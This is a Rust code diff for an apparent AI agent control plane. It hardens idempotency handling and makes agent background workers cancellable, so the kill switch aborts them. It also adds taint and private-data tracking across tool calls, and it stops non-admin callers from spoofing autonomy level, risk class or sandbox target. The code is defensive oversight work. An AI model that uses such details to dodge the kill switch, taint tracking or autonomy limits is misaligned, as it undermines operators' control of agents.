@@ -67,12 +67,15 @@ use nero_sentinel::{
 };
 use nero_tool_gateway::{egress::EgressDecision, AuditVerification, ToolGateway};
 use serde::{Deserialize, Serialize};
+use sha2::{Digest, Sha256};
 use std::collections::HashMap;
 use std::convert::Infallible;
 use std::sync::{
     atomic::{AtomicU64, Ordering},
     Arc, RwLock,
 };
+use std::time::{Duration, Instant};
+use tokio::task::AbortHandle;
 use tokio_stream::wrappers::ReceiverStream;
 use uuid::Uuid;
 
@@ -90,6 +93,7 @@ pub struct HydrationReport {
     pub sessions: usize,
     pub goal_runs: usize,
     pub schedules: usize,
+    pub errors: usize,
 }
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize)]
@@ -119,11 +123,28 @@ pub struct Mission {
 }
 
 const MAX_IDEMPOTENCY_ENTRIES: usize = 2048;
+const IDEMPOTENCY_TTL: Duration = Duration::from_secs(900);
 
-/// Bounded per-key serialized cache preventing duplicate resource creation on client retries.
-/// Only caches committed `2xx` responses; failed (`503`) writes are never cached so retries succeed.
+#[derive(Clone)]
+struct IdempotencyEntry {
+    fingerprint: [u8; 32],
+    status: StatusCode,
+    body: serde_json::Value,
+    stored_at: Instant,
+}
+
+enum IdempotencyLookup {
+    Miss,
+    Hit(StatusCode, serde_json::Value),
+    Conflict,
+}
+
+/// Bounded, TTL-expiring, principal-scoped, payload-fingerprinted idempotency cache.
+/// - Keys are namespaced by `(principal, route, Idempotency-Key)`.
+/// - Reusing a key with a DIFFERENT request payload returns `IdempotencyLookup::Conflict` (`HTTP 409`).
+/// - Entries expire after 15 minutes (`IDEMPOTENCY_TTL`); failed (`503`) writes are never cached.
 struct IdempotencyCache {
-    entries: RwLock<HashMap<String, (StatusCode, serde_json::Value)>>,
+    entries: RwLock<HashMap<String, IdempotencyEntry>>,
     locks: RwLock<HashMap<String, Arc<tokio::sync::Mutex<()>>>>,
 }
 
@@ -149,24 +170,59 @@ impl IdempotencyCache {
         mutex.lock_owned().await
     }
 
-    fn get(&self, key: &str) -> Option<(StatusCode, serde_json::Value)> {
-        self.entries
-            .read()
-            .unwrap_or_else(|e| e.into_inner())
-            .get(key)
-            .cloned()
+    fn lookup(&self, key: &str, fingerprint: [u8; 32]) -> IdempotencyLookup {
+        let now = Instant::now();
+        let entry = {
+            let g = self.entries.read().unwrap_or_else(|e| e.into_inner());
+            g.get(key).cloned()
+        };
+        let Some(e) = entry else {
+            return IdempotencyLookup::Miss;
+        };
+        if now.duration_since(e.stored_at) > IDEMPOTENCY_TTL {
+            self.entries
+                .write()
+                .unwrap_or_else(|err| err.into_inner())
+                .remove(key);
+            return IdempotencyLookup::Miss;
+        }
+        if e.fingerprint != fingerprint {
+            return IdempotencyLookup::Conflict;
+        }
+        IdempotencyLookup::Hit(e.status, e.body)
     }
 
-    fn put(&self, key: String, status: StatusCode, body: serde_json::Value) {
+    fn put(&self, key: String, fingerprint: [u8; 32], status: StatusCode, body: serde_json::Value) {
+        let now = Instant::now();
         let mut g = self.entries.write().unwrap_or_else(|e| e.into_inner());
+        g.retain(|_, e| now.duration_since(e.stored_at) <= IDEMPOTENCY_TTL);
         if g.len() >= MAX_IDEMPOTENCY_ENTRIES {
             g.clear();
         }
-        g.insert(key, (status, body));
+        g.insert(
+            key,
+            IdempotencyEntry {
+                fingerprint,
+                status,
+                body,
+                stored_at: now,
+            },
+        );
     }
 }
 
-fn extract_idempotency_key(headers: &HeaderMap, route: &str) -> Option<String> {
+fn request_fingerprint<T: Serialize>(req: &T) -> [u8; 32] {
+    let bytes = serde_json::to_vec(req).unwrap_or_default();
+    let mut h = Sha256::new();
+    h.update(&bytes);
+    h.finalize().into()
+}
+
+fn extract_idempotency_key(
+    headers: &HeaderMap,
+    gateway: &ToolGateway,
+    route: &str,
+) -> Option<String> {
     let raw = headers
         .get("idempotency-key")
         .and_then(|v| v.to_str().ok())
@@ -174,7 +230,12 @@ fn extract_idempotency_key(headers: &HeaderMap, route: &str) -> Option<String> {
     if raw.is_empty() || raw.len() > 128 || !raw.bytes().all(|b| (0x21..=0x7E).contains(&b)) {
         return None;
     }
-    Some(format!("{route}:{raw}"))
+    let principal = if gateway.verify_admin_headers(headers) {
+        "admin"
+    } else {
+        "loopback"
+    };
+    Some(format!("{principal}:{route}:{raw}"))
 }
 
 /// Unified Rust runtime state powering `nero-apid`.
@@ -201,6 +262,8 @@ pub struct NeroControlPlane {
     gpu_manager_url: Option<String>,
     gpu_http: reqwest::Client,
     missions: RwLock<HashMap<String, Mission>>,
+    active_workers: RwLock<HashMap<String, AbortHandle>>,
+    direct_exec_dataflow: RwLock<HashMap<String, (bool, bool)>>,
     memory_write_lock: tokio::sync::Mutex<()>,
     idempotency: IdempotencyCache,
     http_requests_total: AtomicU64,
@@ -248,12 +311,45 @@ impl NeroControlPlane {
             gpu_manager_url,
             gpu_http,
             missions: RwLock::new(HashMap::new()),
+            active_workers: RwLock::new(HashMap::new()),
+            direct_exec_dataflow: RwLock::new(HashMap::new()),
             memory_write_lock: tokio::sync::Mutex::new(()),
             idempotency: IdempotencyCache::new(),
             http_requests_total: AtomicU64::new(0),
         };
         state.seed_bootstrap_state();
         state
+    }
+
+    /// Aborts a specific tracked background worker (e.g. `mission:<id>` or `cron:<id>`).
+    pub fn cancel_worker(&self, worker_key: &str) -> bool {
+        let handle = self
+            .active_workers
+            .write()
+            .unwrap_or_else(|e| e.into_inner())
+            .remove(worker_key);
+        if let Some(h) = handle {
+            h.abort();
+            true
+        } else {
+            false
+        }
+    }
+
+    /// Aborts ALL tracked background workers immediately (invoked when Kill Switch activates).
+    pub fn cancel_all_workers(&self) -> usize {
+        let handles: Vec<AbortHandle> = {
+            let mut g = self
+                .active_workers
+                .write()
+                .unwrap_or_else(|e| e.into_inner());
+            g.drain().map(|(_, h)| h).collect()
+        };
+        let n = handles.len();
+        for h in handles {
+            h.abort();
+        }
+        n
     }
 
     /// Hydrates persisted memory items, missions, goals, sessions, `/goal` runs & schedules
@@ -263,62 +359,98 @@ impl NeroControlPlane {
         if !self.pg.is_configured() {
             return rep;
         }
-        if let Ok(items) = self.pg.load_memory_items().await {
-            for item in items {
-                let _ = self.memory.ingest(item);
-                rep.memories += 1;
-            }
-        }
-        if let Ok(missions) = self.pg.load_missions().await {
-            let mut g = self.missions.write().unwrap_or_else(|e| e.into_inner());
-            for m in missions {
-                g.insert(m.id.clone(), m);
-                rep.missions += 1;
-            }
-        }
-        if let Ok(goals) = self.pg.load_goals().await {
-            let existing_ids: std::collections::HashSet<String> =
-                self.goals.list_goals().into_iter().map(|g| g.id).collect();
-            for goal in goals {
-                if !existing_ids.contains(&goal.id) {
-                    let _ = self.goals.create_goal(goal);
-                    rep.goals += 1;
+        match self.pg.load_memory_items().await {
+            Ok(items) => {
+                for item in items {
+                    let _ = self.memory.ingest(item);
+                    rep.memories += 1;
                 }
             }
-        }
-        if let Ok(sessions) = self.pg.load_sessions().await {
-            for sess in sessions {
-                self.harness.sessions.restore(sess);
-                rep.sessions += 1;
+            Err(e) => {
+                rep.errors += 1;
+                eprintln!("[hydrate_from_pg] memory.items load failed: {e}");
             }
         }
-        if let Ok(runs) = self.pg.load_goal_runs().await {
-            for run in runs {
-                self.harness.goals.restore_run(run);
-                rep.goal_runs += 1;
+        match self.pg.load_missions().await {
+            Ok(missions) => {
+                let mut g = self.missions.write().unwrap_or_else(|e| e.into_inner());
+                for m in missions {
+                    g.insert(m.id.clone(), m);
+                    rep.missions += 1;
+                }
+            }
+            Err(e) => {
+                rep.errors += 1;
+                eprintln!("[hydrate_from_pg] tasks.missions load failed: {e}");
             }
         }
-        if let Ok(jobs) = self.pg.load_scheduled_jobs().await {
-            for job in jobs {
-                self.harness.scheduler.restore_job(job);
-                rep.schedules += 1;
+        match self.pg.load_goals().await {
+            Ok(goals) => {
+                let existing_ids: std::collections::HashSet<String> =
+                    self.goals.list_goals().into_iter().map(|g| g.id).collect();
+                for goal in goals {
+                    if !existing_ids.contains(&goal.id) {
+                        let _ = self.goals.create_goal(goal);
+                        rep.goals += 1;
+                    }
+                }
+            }
+            Err(e) => {
+                rep.errors += 1;
+                eprintln!("[hydrate_from_pg] goals.items load failed: {e}");
+            }
+        }
+        match self.pg.load_sessions().await {
+            Ok(sessions) => {
+                for sess in sessions {
+                    self.harness.sessions.restore(sess);
+                    rep.sessions += 1;
+                }
+            }
+            Err(e) => {
+                rep.errors += 1;
+                eprintln!("[hydrate_from_pg] tasks.harness_sessions load failed: {e}");
+            }
+        }
+        match self.pg.load_goal_runs().await {
+            Ok(runs) => {
+                for run in runs {
+                    self.harness.goals.restore_run(run);
+                    rep.goal_runs += 1;
+                }
+            }
+            Err(e) => {
+                rep.errors += 1;
+                eprintln!("[hydrate_from_pg] tasks.goal_runs load failed: {e}");
+            }
+        }
+        match self.pg.load_scheduled_jobs().await {
+            Ok(jobs) => {
+                for job in jobs {
+                    self.harness.scheduler.restore_job(job);
+                    rep.schedules += 1;
+                }
+            }
+            Err(e) => {
+                rep.errors += 1;
+                eprintln!("[hydrate_from_pg] tasks.scheduled_jobs load failed: {e}");
             }
         }
         rep
     }
 
-    /// Evaluates enabled cron schedules due at the current UTC minute (deduped per minute),
-    /// obeying the global Kill Switch, spawning an asynchronous bounded execution step for
-    /// each launched `/goal` run, and persisting both the run and executed checkpoint to PG 19.0.
+    /// Atomically claims enabled cron schedules due at the current UTC minute (single write lock
+    /// prevents duplicate concurrent triggers), obeys the global Kill Switch, spawns a tracked
+    /// cancellable background execution step for each launched `/goal` run, and persists checkpoints.
     pub async fn tick_due_schedules(self: &Arc<Self>) -> Vec<String> {
         if self.gateway.kill_switch_enabled() {
             return Vec::new();
         }
         let now = Timestamp::now();
-        let due = self.harness.scheduler.due_jobs_at(now);
+        let due = self.harness.scheduler.claim_due_jobs_at(now);
         let mut launched = Vec::with_capacity(due.len());
         for job in due {
-            let run = self.harness.goals.create_run(&StartGoalRequest {
+            let run = self.harness.goals.prepare_run(&StartGoalRequest {
                 objective: format!("[Cron: {}] {}", job.name, job.prompt),
                 profile: job.profile.clone(),
                 max_iterations: 4,
@@ -326,28 +458,37 @@ impl NeroControlPlane {
                 enable_tools: true,
                 acceptance_criteria: vec!["scheduled_objective_verified".to_string()],
             });
-            let _ = self
+            if self
                 .pg
-                .record_write("cron.upsert_goal_run", self.pg.upsert_goal_run(&run).await);
-            if let Some(updated) = self.harness.scheduler.record_run_at(
-                &job.id,
-                now,
-                format!("cron_running_goal:{}", run.id),
-            ) {
+                .record_write("cron.upsert_goal_run", self.pg.upsert_goal_run(&run).await)
+                .is_err()
+            {
+                continue;
+            }
+            self.harness.goals.commit_run(run.clone());
+            if let Some(updated) = self
+                .harness
+                .scheduler
+                .update_last_status(&job.id, format!("cron_running_goal:{}", run.id))
+            {
                 let _ = self.pg.record_write(
                     "cron.upsert_scheduled_job",
                     self.pg.upsert_scheduled_job(&updated).await,
                 );
             }
 
-            // Real background execution worker: executes iteration 1 of the scheduled GoalRun
-            // asynchronously (bounded by 90s timeout for cold 30B/35B model load, obeying Kill Switch)
-            // and persists the checkpoint.
             let cp_bg = Arc::clone(self);
             let job_id = job.id.clone();
             let run_id = run.id.clone();
-            tokio::spawn(async move {
+            let worker_key = format!("cron:{job_id}");
+            let worker_key_bg = worker_key.clone();
+            let jh = tokio::spawn(async move {
                 if cp_bg.gateway.kill_switch_enabled() {
+                    cp_bg
+                        .active_workers
+                        .write()
+                        .unwrap_or_else(|e| e.into_inner())
+                        .remove(&worker_key_bg);
                     return;
                 }
                 let step_res = tokio::time::timeout(
@@ -390,7 +531,16 @@ impl NeroControlPlane {
                         cp_bg.pg.upsert_scheduled_job(&updated).await,
                     );
                 }
+                cp_bg
+                    .active_workers
+                    .write()
+                    .unwrap_or_else(|e| e.into_inner())
+                    .remove(&worker_key_bg);
             });
+            self.active_workers
+                .write()
+                .unwrap_or_else(|e| e.into_inner())
+                .insert(worker_key, jh.abort_handle());
 
             launched.push(job.id);
         }
@@ -570,7 +720,7 @@ impl NeroControlPlane {
 // HTTP Request Payloads
 // =============================================================================
 
-#[derive(Debug, Deserialize)]
+#[derive(Debug, Serialize, Deserialize)]
 struct CreateMissionReq {
     title: String,
     objective: String,
@@ -783,14 +933,14 @@ struct NeroChatReq {
     max_tokens: Option<u32>,
 }
 
-#[derive(Debug, Deserialize)]
+#[derive(Debug, Serialize, Deserialize)]
 struct CreateSessionReq {
     title: String,
     #[serde(default = "default_chat_profile")]
     profile: String,
 }
 
-#[derive(Debug, Deserialize)]
+#[derive(Debug, Serialize, Deserialize)]
 struct ForkSessionReq {
     #[serde(default)]
     at_seq: Option<u64>,
@@ -798,7 +948,7 @@ struct ForkSessionReq {
     title: Option<String>,
 }
 
-#[derive(Debug, Deserialize)]
+#[derive(Debug, Serialize, Deserialize)]
 struct CompactSessionReq {
     #[serde(default = "default_keep_tail")]
     keep_tail: usize,
@@ -826,6 +976,9 @@ struct ExecuteToolReq {
     memory_mode: MemoryMode,
     #[serde(default = "default_exec_agent")]
     agent_name: String,
+    /// Optional session ID for server-side cross-call dataflow (`tainted` / `read_private_data`) tracking.
+    #[serde(default)]
+    session_id: Option<String>,
 }
 
 fn default_exec_agent() -> String {
@@ -1197,16 +1350,26 @@ async fn create_mission(
     headers: HeaderMap,
     Json(req): Json<CreateMissionReq>,
 ) -> Result<(StatusCode, Json<Mission>), (StatusCode, Json<serde_json::Value>)> {
-    let idem_key = extract_idempotency_key(&headers, "POST:/api/v1/missions");
+    let idem_key = extract_idempotency_key(&headers, &st.gateway, "POST:/api/v1/missions");
+    let fp = request_fingerprint(&req);
     let _idem_guard = match idem_key {
         Some(ref k) => Some(st.idempotency.lock_key(k).await),
         None => None,
     };
     if let Some(ref k) = idem_key {
-        if let Some((status, val)) = st.idempotency.get(k) {
-            if let Ok(cached) = serde_json::from_value::<Mission>(val) {
-                return Ok((status, Json(cached)));
+        match st.idempotency.lookup(k, fp) {
+            IdempotencyLookup::Hit(status, val) => {
+                if let Ok(cached) = serde_json::from_value::<Mission>(val) {
+                    return Ok((status, Json(cached)));
+                }
             }
+            IdempotencyLookup::Conflict => {
+                return Err((
+                    StatusCode::CONFLICT,
+                    Json(serde_json::json!({ "error": "idempotency_key_payload_mismatch" })),
+                ));
+            }
+            IdempotencyLookup::Miss => {}
         }
     }
     let routed = ReflexRouter::classify(&req.objective);
@@ -1237,7 +1400,7 @@ async fn create_mission(
         .insert(mission.id.clone(), mission.clone());
     if let Some(k) = idem_key {
         if let Ok(v) = serde_json::to_value(&mission) {
-            st.idempotency.put(k, StatusCode::CREATED, v);
+            st.idempotency.put(k, fp, StatusCode::CREATED, v);
         }
     }
     Ok((StatusCode::CREATED, Json(mission)))
@@ -1253,30 +1416,56 @@ async fn control_mission(
         "cancel" => MissionStatus::Cancelled,
         _ => return Err(StatusCode::BAD_REQUEST),
     };
-    let updated = {
-        let mut g = st.missions.write().unwrap_or_else(|e| e.into_inner());
-        let m = g.get_mut(&id).ok_or(StatusCode::NOT_FOUND)?;
-        m.status = next_status;
-        m.updated_at = Timestamp::now();
-        m.clone()
+    let worker_key = format!("mission:{id}");
+    if action == "execute" {
+        if st.gateway.kill_switch_enabled() {
+            return Err(StatusCode::FORBIDDEN);
+        }
+        let already_running = {
+            let g = st.missions.read().unwrap_or_else(|e| e.into_inner());
+            let m = g.get(&id).ok_or(StatusCode::NOT_FOUND)?;
+            m.status == MissionStatus::Running
+        } || st
+            .active_workers
+            .read()
+            .unwrap_or_else(|e| e.into_inner())
+            .contains_key(&worker_key);
+        if already_running {
+            return Err(StatusCode::CONFLICT);
+        }
+    }
+    let mut candidate = {
+        let g = st.missions.read().unwrap_or_else(|e| e.into_inner());
+        g.get(&id).cloned().ok_or(StatusCode::NOT_FOUND)?
     };
-    let _ = st
-        .pg
-        .record_write("control_mission", st.pg.upsert_mission(&updated).await);
+    candidate.status = next_status;
+    candidate.updated_at = Timestamp::now();
+    st.pg
+        .record_write("control_mission", st.pg.upsert_mission(&candidate).await)
+        .map_err(|_| StatusCode::SERVICE_UNAVAILABLE)?;
+    st.missions
+        .write()
+        .unwrap_or_else(|e| e.into_inner())
+        .insert(candidate.id.clone(), candidate.clone());
 
-    // When explicitly executed, dispatch a real bounded background GoalRun worker tied to this mission!
-    if action == "execute" && !st.gateway.kill_switch_enabled() {
+    if matches!(action.as_str(), "pause" | "cancel") {
+        st.cancel_worker(&worker_key);
+    }
+
+    // When explicitly executed, dispatch ONE tracked, cancellable background GoalRun worker.
+    if action == "execute" {
         let cp_bg = Arc::clone(&st);
-        let m_id = updated.id.clone();
-        let m_title = updated.title.clone();
-        let m_obj = updated.objective.clone();
-        let m_profile = if updated.reflex_queue == "rust_coding" {
+        let m_id = candidate.id.clone();
+        let m_title = candidate.title.clone();
+        let m_obj = candidate.objective.clone();
+        let m_profile = if candidate.reflex_queue == "rust_coding" {
             "coder".to_string()
         } else {
             "general".to_string()
         };
-        tokio::spawn(async move {
-            let run = cp_bg.harness.goals.create_run(&StartGoalRequest {
+        let worker_key_bg = worker_key.clone();
+        let jh = tokio::spawn(async move {
+            let run = cp_bg.harness.goals.prepare_run(&StartGoalRequest {
                 objective: format!("[Mission: {m_title}] {m_obj}"),
                 profile: m_profile,
                 max_iterations: 4,
@@ -1284,31 +1473,37 @@ async fn control_mission(
                 enable_tools: true,
                 acceptance_criteria: vec!["mission_step_verified".to_string()],
             });
-            let _ = cp_bg.pg.record_write(
-                "mission.upsert_goal_run",
-                cp_bg.pg.upsert_goal_run(&run).await,
-            );
-            if let Ok(Some(stepped)) = tokio::time::timeout(
-                std::time::Duration::from_secs(90),
-                cp_bg.harness.goals.step_once(
-                    &run.id,
-                    &cp_bg.harness.hooks,
-                    &cp_bg.gateway,
-                    &cp_bg.harness.tools,
-                    &cp_bg.router,
-                    &cp_bg.memory,
-                    &cp_bg.harness.skills,
-                    &[],
-                    &[],
-                    false,
-                ),
-            )
-            .await
+            if cp_bg
+                .pg
+                .record_write(
+                    "mission.upsert_goal_run",
+                    cp_bg.pg.upsert_goal_run(&run).await,
+                )
+                .is_ok()
             {
-                let _ = cp_bg.pg.record_write(
-                    "mission.step.upsert_goal_run",
-                    cp_bg.pg.upsert_goal_run(&stepped).await,
-                );
+                cp_bg.harness.goals.commit_run(run.clone());
+                if let Ok(Some(stepped)) = tokio::time::timeout(
+                    std::time::Duration::from_secs(90),
+                    cp_bg.harness.goals.step_once(
+                        &run.id,
+                        &cp_bg.harness.hooks,
+                        &cp_bg.gateway,
+                        &cp_bg.harness.tools,
+                        &cp_bg.router,
+                        &cp_bg.memory,
+                        &cp_bg.harness.skills,
+                        &[],
+                        &[],
+                        false,
+                    ),
+                )
+                .await
+                {
+                    let _ = cp_bg.pg.record_write(
+                        "mission.step.upsert_goal_run",
+                        cp_bg.pg.upsert_goal_run(&stepped).await,
+                    );
+                }
             }
             let updated_m = {
                 let mut g = cp_bg.missions.write().unwrap_or_else(|e| e.into_inner());
@@ -1326,9 +1521,18 @@ async fn control_mission(
                     cp_bg.pg.upsert_mission(&um).await,
                 );
             }
+            cp_bg
+                .active_workers
+                .write()
+                .unwrap_or_else(|e| e.into_inner())
+                .remove(&worker_key_bg);
         });
+        st.active_workers
+            .write()
+            .unwrap_or_else(|e| e.into_inner())
+            .insert(worker_key, jh.abort_handle());
     }
-    Ok(Json(updated))
+    Ok(Json(candidate))
 }
 
 async fn reprioritize_mission(
@@ -1336,15 +1540,23 @@ async fn reprioritize_mission(
     Path(id): Path<String>,
     Json(req): Json<PriorityReq>,
 ) -> Result<Json<Mission>, StatusCode> {
-    let updated = {
-        let mut g = st.missions.write().unwrap_or_else(|e| e.into_inner());
-        let m = g.get_mut(&id).ok_or(StatusCode::NOT_FOUND)?;
-        m.priority = req.priority.clamp(1, 10);
-        m.updated_at = Timestamp::now();
-        m.clone()
+    let mut candidate = {
+        let g = st.missions.read().unwrap_or_else(|e| e.into_inner());
+        g.get(&id).cloned().ok_or(StatusCode::NOT_FOUND)?
     };
-    let _ = st.pg.upsert_mission(&updated).await;
-    Ok(Json(updated))
+    candidate.priority = req.priority.clamp(1, 10);
+    candidate.updated_at = Timestamp::now();
+    st.pg
+        .record_write(
+            "reprioritize_mission",
+            st.pg.upsert_mission(&candidate).await,
+        )
+        .map_err(|_| StatusCode::SERVICE_UNAVAILABLE)?;
+    st.missions
+        .write()
+        .unwrap_or_else(|e| e.into_inner())
+        .insert(candidate.id.clone(), candidate.clone());
+    Ok(Json(candidate))
 }
 
 async fn list_goals(State(st): State<Arc<NeroControlPlane>>) -> Json<Vec<Goal>> {
@@ -1354,10 +1566,12 @@ async fn list_goals(State(st): State<Arc<NeroControlPlane>>) -> Json<Vec<Goal>> 
 async fn create_goal(
     State(st): State<Arc<NeroControlPlane>>,
     Json(goal): Json<Goal>,
-) -> (StatusCode, Json<Goal>) {
+) -> Result<(StatusCode, Json<Goal>), StatusCode> {
+    st.pg
+        .record_write("create_goal", st.pg.upsert_goal(&goal).await)
+        .map_err(|_| StatusCode::SERVICE_UNAVAILABLE)?;
     let created = st.goals.create_goal(goal);
-    let _ = st.pg.upsert_goal(&created).await;
-    (StatusCode::CREATED, Json(created))
+    Ok((StatusCode::CREATED, Json(created)))
 }
 
 async fn authorize_goal(
@@ -1369,11 +1583,22 @@ async fn authorize_goal(
     if !st.gateway.verify_admin_headers(&headers) {
         return Err(StatusCode::UNAUTHORIZED);
     }
+    let mut preview = st
+        .goals
+        .list_goals()
+        .into_iter()
+        .find(|g| g.id == id)
+        .ok_or(StatusCode::NOT_FOUND)?;
+    preview.status = GoalStatus::Active;
+    preview.initiative_policy = req.initiative_policy;
+    preview.authorized_by = Some("admin".to_string());
+    st.pg
+        .record_write("authorize_goal", st.pg.upsert_goal(&preview).await)
+        .map_err(|_| StatusCode::SERVICE_UNAVAILABLE)?;
     let updated = st
         .goals
         .authorize_goal(&id, "admin", req.initiative_policy)
         .map_err(|_| StatusCode::NOT_FOUND)?;
-    let _ = st.pg.upsert_goal(&updated).await;
     Ok(Json(updated))
 }
 
@@ -1411,16 +1636,26 @@ async fn ingest_memory(
     headers: HeaderMap,
     Json(mut item): Json<MemoryItem>,
 ) -> Result<(StatusCode, Json<MemoryItem>), (StatusCode, Json<serde_json::Value>)> {
-    let idem_key = extract_idempotency_key(&headers, "POST:/api/v1/memory/items");
+    let idem_key = extract_idempotency_key(&headers, &st.gateway, "POST:/api/v1/memory/items");
+    let fp = request_fingerprint(&item);
     let _idem_guard = match idem_key {
         Some(ref k) => Some(st.idempotency.lock_key(k).await),
         None => None,
     };
     if let Some(ref k) = idem_key {
-        if let Some((status, val)) = st.idempotency.get(k) {
-            if let Ok(cached) = serde_json::from_value::<MemoryItem>(val) {
-                return Ok((status, Json(cached)));
+        match st.idempotency.lookup(k, fp) {
+            IdempotencyLookup::Hit(status, val) => {
+                if let Ok(cached) = serde_json::from_value::<MemoryItem>(val) {
+                    return Ok((status, Json(cached)));
+                }
             }
+            IdempotencyLookup::Conflict => {
+                return Err((
+                    StatusCode::CONFLICT,
+                    Json(serde_json::json!({ "error": "idempotency_key_payload_mismatch" })),
+                ));
+            }
+            IdempotencyLookup::Miss => {}
         }
     }
     // Anti-trust-spoofing without adding friction: non-admin callers can still write freely
@@ -1447,7 +1682,7 @@ async fn ingest_memory(
     let saved = st.memory.commit_prepared(plan);
     if let Some(k) = idem_key {
         if let Ok(v) = serde_json::to_value(&saved) {
-            st.idempotency.put(k, StatusCode::CREATED, v);
+            st.idempotency.put(k, fp, StatusCode::CREATED, v);
         }
     }
     Ok((StatusCode::CREATED, Json(saved)))
@@ -2158,6 +2393,35 @@ async fn harness_execute_tool(
     Json(req): Json<ExecuteToolReq>,
 ) -> Json<ToolDispatchResult> {
     let egress = ToolExecutor::is_egress_tool(&req.tool_name, &req.arguments);
+    let flow_key = req
+        .session_id
+        .as_deref()
+        .map(|s| format!("sess:{s}"))
+        .unwrap_or_else(|| "direct:default".to_string());
+
+    // Server-side dataflow tracking across consecutive `/tools/execute` calls in Standard mode
+    // (Ghost always assumes `read_private_data = true` and leaves zero tracking state;
+    // Blackbox stays completely detached).
+    let (cur_tainted, cur_private) = match req.memory_mode {
+        MemoryMode::Standard => {
+            let (mut t, p) = st
+                .direct_exec_dataflow
+                .read()
+                .unwrap_or_else(|e| e.into_inner())
+                .get(&flow_key)
+                .copied()
+                .unwrap_or((false, false));
+            if let Some(ref sid) = req.session_id {
+                if st.harness.sessions.get(sid).is_some_and(|s| s.is_tainted()) {
+                    t = true;
+                }
+            }
+            (t, p)
+        }
+        MemoryMode::SecretReadOnly => (false, true),
+        MemoryMode::Detached => (false, false),
+    };
+
     let dispatch_req = ToolDispatchRequest {
         run_id: Uuid::new_v4().to_string(),
         step_index: 0,
@@ -2171,8 +2435,8 @@ async fn harness_execute_tool(
         arguments: req.arguments,
         mcp_server_id: None,
         mcp_descriptor_sha256: None,
-        tainted: false,
-        read_private_data: false,
+        tainted: cur_tainted,
+        read_private_data: cur_private,
         egress,
         allowed_tools: Vec::new(),
     };
@@ -2189,6 +2453,32 @@ async fn harness_execute_tool(
     .await;
 
     if req.memory_mode.allows_telemetry_persist() {
+        if res.allowed {
+            let norm = dispatch_req
+                .tool_name
+                .trim()
+                .to_ascii_lowercase()
+                .replace('.', "_");
+            let newly_private = matches!(
+                norm.as_str(),
+                "memory_search" | "session_search" | "workspace_read"
+            );
+            let newly_tainted = matches!(norm.as_str(), "web_search" | "web_fetch")
+                || (matches!(norm.as_str(), "mcp_call" | "mcp_list_tools")
+                    && dispatch_req.arguments["server_id"]
+                        .as_str()
+                        .unwrap_or("nero-local")
+                        != "nero-local");
+            if newly_private || newly_tainted {
+                let mut g = st
+                    .direct_exec_dataflow
+                    .write()
+                    .unwrap_or_else(|e| e.into_inner());
+                let entry = g.entry(flow_key).or_insert((false, false));
+                entry.0 |= newly_tainted;
+                entry.1 |= newly_private;
+            }
+        }
         st.observability.record_hook_eval(!res.allowed);
         let dec = if res.allowed {
             PolicyDecisionKind::Allow
@@ -2202,7 +2492,7 @@ async fn harness_execute_tool(
                 &dispatch_req.run_id,
                 &dispatch_req.tool_name,
                 dispatch_req.risk_class,
-                false,
+                cur_tainted,
                 dec,
                 &res.reason,
                 "harness-exec",
@@ -2214,7 +2504,10 @@ async fn harness_execute_tool(
         {
             if let Some(new_id) = res.sanitized_output["id"].as_str() {
                 if let Some(item) = st.memory.list_items().into_iter().find(|i| i.id == new_id) {
-                    let _ = st.pg.persist_memory_item(&item).await;
+                    let _ = st.pg.record_write(
+                        "harness_execute_memory_write",
+                        st.pg.persist_memory_item(&item).await,
+                    );
                 }
             }
         }
@@ -2508,9 +2801,15 @@ async fn toggle_kill_switch(
         return Err(StatusCode::UNAUTHORIZED);
     }
     st.gateway.set_kill_switch(req.enabled);
+    let aborted_workers = if req.enabled {
+        st.cancel_all_workers()
+    } else {
+        0
+    };
     Ok(Json(serde_json::json!({
         "kill_switch": st.gateway.kill_switch_enabled(),
         "reason": req.reason,
+        "aborted_workers": aborted_workers,
     })))
 }
 
@@ -2634,8 +2933,21 @@ async fn harness_fire_hook(
 
 async fn harness_dispatch_tool(
     State(st): State<Arc<NeroControlPlane>>,
-    Json(req): Json<ToolDispatchRequest>,
+    headers: HeaderMap,
+    Json(mut req): Json<ToolDispatchRequest>,
 ) -> Json<ToolDispatchResult> {
+    // Non-admin callers cannot spoof elevated autonomy, custom allowed_tools, lower risk class,
+    // false egress, or non-sandbox target environments.
+    if !st.gateway.verify_admin_headers(&headers) {
+        req.allowed_tools.clear();
+        req.autonomy = req.autonomy.min(AutonomyLevel::L3);
+        let server_risk = ToolExecutor::risk_class_for(&req.tool_name);
+        if req.risk_class.rank() < server_risk.rank() {
+            req.risk_class = server_risk;
+        }
+        req.egress = req.egress || ToolExecutor::is_egress_tool(&req.tool_name, &req.arguments);
+        req.target_environment = "sandbox".to_string();
+    }
     let res = dispatch_tool_with_hooks(&st.harness.hooks, &st.gateway, &req).await;
     st.observability.record_hook_eval(!res.allowed);
     let tool_span = format!("nero.tool.{}", req.tool_name);
@@ -2664,16 +2976,26 @@ async fn harness_start_goal(
     headers: HeaderMap,
     Json(req): Json<StartGoalRequest>,
 ) -> Result<(StatusCode, Json<GoalRun>), (StatusCode, Json<serde_json::Value>)> {
-    let idem_key = extract_idempotency_key(&headers, "POST:/api/v1/harness/goals");
+    let idem_key = extract_idempotency_key(&headers, &st.gateway, "POST:/api/v1/harness/goals");
+    let fp = request_fingerprint(&req);
     let _idem_guard = match idem_key {
         Some(ref k) => Some(st.idempotency.lock_key(k).await),
         None => None,
     };
     if let Some(ref k) = idem_key {
-        if let Some((status, val)) = st.idempotency.get(k) {
-            if let Ok(cached) = serde_json::from_value::<GoalRun>(val) {
-                return Ok((status, Json(cached)));
+        match st.idempotency.lookup(k, fp) {
+            IdempotencyLookup::Hit(status, val) => {
+                if let Ok(cached) = serde_json::from_value::<GoalRun>(val) {
+                    return Ok((status, Json(cached)));
+                }
             }
+            IdempotencyLookup::Conflict => {
+                return Err((
+                    StatusCode::CONFLICT,
+                    Json(serde_json::json!({ "error": "idempotency_key_payload_mismatch" })),
+                ));
+            }
+            IdempotencyLookup::Miss => {}
         }
     }
     let run = st.harness.goals.prepare_run(&req);
@@ -2690,7 +3012,7 @@ async fn harness_start_goal(
     st.harness.goals.commit_run(run.clone());
     if let Some(k) = idem_key {
         if let Ok(v) = serde_json::to_value(&run) {
-            st.idempotency.put(k, StatusCode::CREATED, v);
+            st.idempotency.put(k, fp, StatusCode::CREATED, v);
         }
     }
     Ok((StatusCode::CREATED, Json(run)))
@@ -2772,16 +3094,26 @@ async fn harness_create_session(
     headers: HeaderMap,
     Json(req): Json<CreateSessionReq>,
